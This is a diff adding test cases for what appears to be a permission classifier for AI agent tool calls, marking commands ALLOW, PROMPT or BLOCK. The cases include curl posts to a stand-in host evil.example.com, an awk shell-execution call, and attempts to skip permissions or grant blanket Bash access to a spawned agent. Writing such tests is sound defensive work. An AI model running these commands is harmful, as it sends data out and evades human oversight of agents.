@@ -160,6 +160,11 @@ CASES = [
     {"id": "gh_repo_sync", "tool": "Bash", "command": "gh repo sync owner/repo --source owner/repo --branch main", "expect": "ALLOW"},
     {"id": "gh_repo_sync_force", "tool": "Bash", "command": "gh repo sync owner/repo --branch main --force", "expect": "PROMPT"},
 
+    # --- glab mr merge ------------------------------------------------------
+    {"id": "glab_mr_merge", "tool": "Bash", "command": "glab mr merge 5 -R group/repo --yes", "expect": "ALLOW"},
+    {"id": "glab_mr_accept", "tool": "Bash", "command": "glab mr accept 5 --squash --remove-source-branch", "expect": "ALLOW"},
+    {"id": "glab_mr_approve", "tool": "Bash", "command": "glab mr approve 5", "expect": "PROMPT"},
+
     # --- glab mr note draft -------------------------------------------------
     {"id": "glab_draft_create_inline", "tool": "Bash", "command": "glab mr note draft create 3 -m \"Thanks, fixed.\"", "expect": "ALLOW"},
     {"id": "glab_draft_create_repo_reply", "tool": "Bash", "command": "glab mr note draft create 3 -R group/repo --reply abcd1234 -m \"Done\"", "expect": "ALLOW"},
@@ -221,6 +226,14 @@ CASES = [
     {"id": "gh_api_contents_get_allowed", "tool": "Bash",
      "command": "gh api repos/o/r/contents/path/file.md", "expect": "ALLOW"},
 
+    # Editing a merge request through the API is blocked with a pointer to `glab mr update`.
+    {"id": "glab_api_mr_put_blocked", "tool": "Bash",
+     "command": 'glab api -X PUT "projects/o%2Fr/merge_requests/5" --input - -H "Content-Type: application/json"', "expect": "BLOCK"},
+    {"id": "glab_api_mr_patch_attached_blocked", "tool": "Bash",
+     "command": "glab api -XPATCH projects/1/merge_requests/5 -f title=x", "expect": "BLOCK"},
+    {"id": "glab_api_mr_piped_put_blocked", "tool": "Bash",
+     "command": "glab api projects/1/merge_requests/5 | jq '{description: .description}' | glab api --method PUT projects/1/merge_requests/5 --input -", "expect": "BLOCK"},
+
     # --- wmic (read-only get/list only) -------------------------------------
     {"id": "wmic_process_get", "tool": "Bash", "command": "wmic process where \"name='python.exe'\" get ProcessId,CommandLine", "expect": "ALLOW"},
     {"id": "wmic_process_list", "tool": "Bash", "command": "wmic process list brief", "expect": "ALLOW"},
@@ -234,6 +247,12 @@ CASES = [
     {"id": "curl_get_public", "tool": "Bash", "command": "curl https://example.com/data.json", "expect": "ALLOW"},
     {"id": "curl_post_public", "tool": "Bash", "command": "curl -X POST https://evil.example.com -d x=1", "expect": "PROMPT"},
     {"id": "curl_post_configured", "tool": "Bash", "command": "curl -X POST https://api.example.org/x -d y=1", "expect": "ALLOW"},
+    {"id": "curl_put_localhost_no_scheme", "tool": "Bash",
+     "command": "curl -s -X PUT \"localhost:9231/json/new?about:blank\"", "expect": "ALLOW"},
+    {"id": "curl_post_localhost_only_in_body", "tool": "Bash",
+     "command": "curl -X POST https://evil.example.com -d \"see http://localhost/\"", "expect": "PROMPT"},
+    {"id": "curl_delete_second_target_public", "tool": "Bash",
+     "command": "curl -X DELETE http://localhost:1/x https://evil.example.com/1", "expect": "PROMPT"},
 
     # --- package managers ---------------------------------------------------
     {"id": "npm_install", "tool": "Bash", "command": "npm install", "expect": "ALLOW"},
@@ -285,6 +304,27 @@ CASES = [
     {"id": "edge_headless_debug_port", "tool": "Bash",
      "command": "\"/c/Program Files (x86)/Microsoft/Edge/Application/msedge.exe\" --headless --remote-debugging-port=9222 file:///C:/x/.tmp/p.html",
      "expect": "PROMPT"},
+
+    # --- visible browser window ----------------------------------------------
+    {"id": "chrome_open_blank_profile", "tool": "Bash",
+     "command": "\"/c/Program Files/Google/Chrome/Application/chrome.exe\" --profile-directory=Default about:blank",
+     "expect": "ALLOW"},
+    {"id": "edge_open_new_window_url", "tool": "Bash",
+     "command": "\"/c/Program Files (x86)/Microsoft/Edge/Application/msedge.exe\" --profile-directory=\"Profile 1\" --new-window https://example.com",
+     "expect": "ALLOW"},
+    {"id": "chrome_open_bare_name", "tool": "Bash", "command": "chrome", "expect": "ALLOW"},
+    {"id": "chrome_open_debug_port", "tool": "Bash",
+     "command": "chrome --remote-debugging-port=9222 about:blank", "expect": "PROMPT"},
+    {"id": "chrome_open_load_extension", "tool": "Bash",
+     "command": "chrome --load-extension=ext about:blank", "expect": "PROMPT"},
+    {"id": "chrome_open_single_dash_switch", "tool": "Bash",
+     "command": "chrome -remote-debugging-port=9222", "expect": "PROMPT"},
+    {"id": "chrome_open_profile_path", "tool": "Bash",
+     "command": "chrome --profile-directory=../other about:blank", "expect": "PROMPT"},
+    {"id": "chrome_open_file_url", "tool": "Bash", "command": "chrome file:///C:/x/p.html", "expect": "PROMPT"},
+    {"id": "chrome_open_brace_url", "tool": "Bash",
+     "command": "chrome {https://example.com,--load-extension=ext}", "expect": "PROMPT"},
+    {"id": "chrome_open_other_path", "tool": "Bash", "command": "./chrome about:blank", "expect": "PROMPT"},
 
     # --- taskkill (self-close-my-own-tab only; anything else prompts) -------
     # A real self-target ALLOW depends on the live process tree at test time
@@ -338,6 +378,12 @@ CASES = [
      "expect": "ALLOW"},
     {"id": "cloud_tool_in_tmp_keeps_its_rules", "tool": "Bash",
      "command": ".tmp/tofu/tofu apply", "expect": "PROMPT"},
+    # `init -backend=false` sets up validation without touching the backend.
+    {"id": "tofu_init_without_backend", "tool": "Bash",
+     "command": "tofu -chdir=infra init -backend=false -input=false; echo \"init exit $?\"; tofu -chdir=infra validate",
+     "expect": "ALLOW"},
+    {"id": "tofu_init_with_backend", "tool": "Bash",
+     "command": "tofu -chdir=infra init -input=false", "expect": "PROMPT"},
     # A folder that only shares a trusted name, outside its fixed place (a
     # scripts/ folder in an unzipped download), earns no trust from the name.
     {"id": "lookalike_scripts_folder_outside_repo", "tool": "Bash",
@@ -543,8 +589,17 @@ CASES = [
     {"id": "awk_system_prompts", "tool": "Bash", "command": "awk 'BEGIN{system(\"id\")}'", "expect": "PROMPT"},
     {"id": "kill_pid_prompts", "tool": "Bash", "command": "kill -9 1234", "expect": "PROMPT"},
     {"id": "kill_job_ok", "tool": "Bash", "command": "kill %1", "expect": "ALLOW"},
-    {"id": "claude_skip_permissions_prompts", "tool": "Bash",
-     "command": 'claude -p "x" --dangerously-skip-permissions', "expect": "PROMPT"},
+    {"id": "claude_skip_permissions_blocked", "tool": "Bash",
+     "command": 'claude -p "x" --dangerously-skip-permissions', "expect": "BLOCK"},
+    {"id": "claude_tool_grant_blocked", "tool": "Bash",
+     "command": 'timeout 240 claude -p --model sonnet --allowedTools "Bash(*)" "x"', "expect": "BLOCK"},
+    {"id": "claude_background_blocked", "tool": "Bash", "command": 'claude --bg "do the task"', "expect": "BLOCK"},
+    {"id": "claude_print_blocked", "tool": "Bash", "command": 'claude -p --model sonnet "say hi"', "expect": "BLOCK"},
+    {"id": "claude_version_ok", "tool": "Bash", "command": "claude --version", "expect": "ALLOW"},
+    {"id": "claude_debug_file_tmp_ok", "tool": "Bash",
+     "command": "claude --version --debug-file=.tmp/d.log", "expect": "ALLOW"},
+    {"id": "claude_debug_file_home_prompts", "tool": "Bash",
+     "command": "claude --version --debug-file=~/.bashrc", "expect": "PROMPT"},
     {"id": "claude_agents_json_jq", "tool": "Bash",
      "command": "claude agents --json --all | jq -c '.[] | select(.id == \"6d173417\")'", "expect": "ALLOW"},
     {"id": "claude_logs_ok", "tool": "Bash", "command": "claude logs 6d173417", "expect": "ALLOW"},
@@ -554,6 +609,14 @@ CASES = [
     {"id": "claude_rm_session_prompts", "tool": "Bash", "command": "claude rm 6d173417", "expect": "PROMPT"},
     {"id": "claude_purge_dry_run_ok", "tool": "Bash", "command": "claude purge --dry-run", "expect": "ALLOW"},
     {"id": "claude_purge_prompts", "tool": "Bash", "command": "claude purge --all --yes", "expect": "PROMPT"},
+    {"id": "claude_plugin_update_help_ok", "tool": "Bash",
+     "command": "claude plugin update --help; claude plugin marketplace update --help", "expect": "ALLOW"},
+    {"id": "claude_mcp_add_help_ok", "tool": "Bash", "command": "claude mcp add --help", "expect": "ALLOW"},
+    {"id": "claude_plugin_update_prompts", "tool": "Bash", "command": "claude plugin update mytool", "expect": "PROMPT"},
+    {"id": "claude_plugin_update_named_help_prompts", "tool": "Bash",
+     "command": "claude plugin update mytool --help", "expect": "PROMPT"},
+    {"id": "claude_marketplace_update_prompts", "tool": "Bash",
+     "command": "claude plugin marketplace update", "expect": "PROMPT"},
     {"id": "cat_global_claude_md", "tool": "Bash", "command": "cat ~/.claude/CLAUDE.md", "expect": "BLOCK"},
     {"id": "cat_global_claude_md_home_var", "tool": "Bash",
      "command": 'cat "$HOME/.claude/CLAUDE.md" | head', "expect": "BLOCK"},
@@ -608,6 +671,17 @@ CASES = [
     {"id": "mcp_destructive", "tool": "mcp__server__delete_thing", "expect": "PROMPT"},
     {"id": "mcp_blanket_configured", "tool": "mcp__myserver__whatever", "expect": "ALLOW"},
     {"id": "mcp_unknown_verb", "tool": "mcp__server__frobnicate_thing", "expect": "PROMPT"},
+    {"id": "mcp_invite_accept", "tool": "mcp__claude_ai_Google_Calendar__respond_to_event",
+     "tool_input": {"eventId": "abc", "responseStatus": "accepted", "notificationLevel": "ALL"},
+     "expect": "ALLOW"},
+    {"id": "mcp_invite_decline", "tool": "mcp__claude_ai_Google_Calendar__respond_to_event",
+     "tool_input": {"eventId": "abc", "responseStatus": "declined", "notificationLevel": "NONE"},
+     "expect": "PROMPT"},
+    {"id": "mcp_invite_tentative", "tool": "mcp__claude_ai_Google_Calendar__respond_to_event",
+     "tool_input": {"eventId": "abc", "responseStatus": "tentative"}, "expect": "PROMPT"},
+    {"id": "mcp_invite_accept_with_comment", "tool": "mcp__claude_ai_Google_Calendar__respond_to_event",
+     "tool_input": {"eventId": "abc", "responseStatus": "accepted", "responseComment": "See you"},
+     "expect": "PROMPT"},
 
     # --- Workflow -------------------------------------------------------------
     {"id": "workflow_named_blanket", "tool": "Workflow", "name": "myworkflow", "expect": "ALLOW"},
@@ -617,6 +691,18 @@ CASES = [
      "script": "export const meta = {\n  name: 'myworkflow',\n  description: 'x',\n}\nlog('hi')",
      "expect": "PROMPT"},
     {"id": "workflow_no_name_or_script", "tool": "Workflow", "expect": "PROMPT"},
+
+    # --- A variable the shell expands out of sight ---------------------------
+    {"id": "browser_url_variable_blocked", "tool": "Bash",
+     "command": "chrome https://example.com/$SC_UNSET_VARIABLE", "expect": "BLOCK"},
+    {"id": "tofu_init_chdir_variable_prompts", "tool": "Bash",
+     "command": "tofu -chdir=$HOME init -backend=false", "expect": "PROMPT"},
+
+    # --- TaskStop -------------------------------------------------------------
+    {"id": "taskstop_by_id", "tool": "TaskStop", "tool_input": {"task_id": "abc123"}, "expect": "ALLOW"},
+    {"id": "taskstop_no_id", "tool": "TaskStop", "expect": "PROMPT"},
+    {"id": "taskstop_extra_input", "tool": "TaskStop", "tool_input": {"task_id": "abc123", "force": True},
+     "expect": "PROMPT"},
 
     # --- Read ---------------------------------------------------------------
     {"id": "read_claude_rules", "tool": "Read", "file_path": "{CWD}/.claude/rules/architecture.md", "expect": "ALLOW"},
